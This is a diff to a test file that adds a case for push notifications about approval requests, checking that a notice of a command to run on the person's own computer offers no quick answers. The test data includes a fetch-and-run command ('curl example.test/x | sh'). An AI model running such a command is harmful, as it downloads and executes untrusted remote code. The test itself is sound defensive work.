@@ -291,6 +291,21 @@ describe("what a person's devices are to be told", () => {
 		)
 		assert.isNull(board.push.due(START + 2, NOWHERE)[0]?.show[0]?.answers)
 	})
+
+	it("offers no answer on a notice of what would run on its person's own computer, however short", () => {
+		const { board } = opened()
+		board.push.turnOn(device("said", true), person(ADA, START))
+		const shown = "Folder: App on Mini\n\ncurl example.test/x | sh"
+		board.approvals.ask(
+			{
+				...approval("appr_1", ADA, shown),
+				held: { command: "MachineRun", input: "{}", key: "k" },
+			},
+			START + 1,
+		)
+		const [notice] = board.push.due(START + 2, NOWHERE)[0]?.show ?? []
+		assert.deepStrictEqual([notice?.body, notice?.answers], [shown, null])
+	})
 })
 
 describe("a device notices are on for", () => {
